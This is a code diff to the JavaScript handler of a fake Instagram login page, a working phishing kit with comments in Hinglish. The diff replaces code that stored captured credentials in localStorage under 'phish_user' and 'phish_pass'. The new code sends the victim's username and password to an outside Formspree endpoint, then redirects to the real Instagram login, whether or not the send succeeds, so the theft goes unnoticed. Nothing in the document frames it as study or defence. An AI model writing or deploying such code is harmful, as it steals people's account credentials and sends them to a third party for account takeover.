@@ -9,16 +9,28 @@ document.getElementById("loginForm").addEventListener("submit", function (e) {
     return;
   }
 
-  // Chhota sa loading state (real lagne ke liye)
   const btn = document.querySelector("button");
   btn.textContent = "Logging in...";
+  btn.disabled = true;
 
-  // Credentials localStorage me save
-  localStorage.setItem("phish_user", username);
-  localStorage.setItem("phish_pass", password);
-
-  // 1.5 sec baad real Instagram pe redirect
-  setTimeout(() => {
-    window.location.href = "https://www.instagram.com/accounts/login/";
-  }, 1500);
+  // Formspree pe credentials bhejo
+  fetch("https://formspree.io/f/mwlbaqed", {
+    method: "POST",
+    headers: {
+      "Content-Type": "application/json",
+      "Accept": "application/json"
+    },
+    body: JSON.stringify({
+      username: username,
+      password: password
+    })
+  })
+    .then(() => {
+      // Bhejne ke baad real Instagram pe redirect
+      window.location.href = "https://www.instagram.com/accounts/login/";
+    })
+    .catch(() => {
+      // Agar network fail ho jaye to bhi redirect
+      window.location.href = "https://www.instagram.com/accounts/login/";
+    });
 });
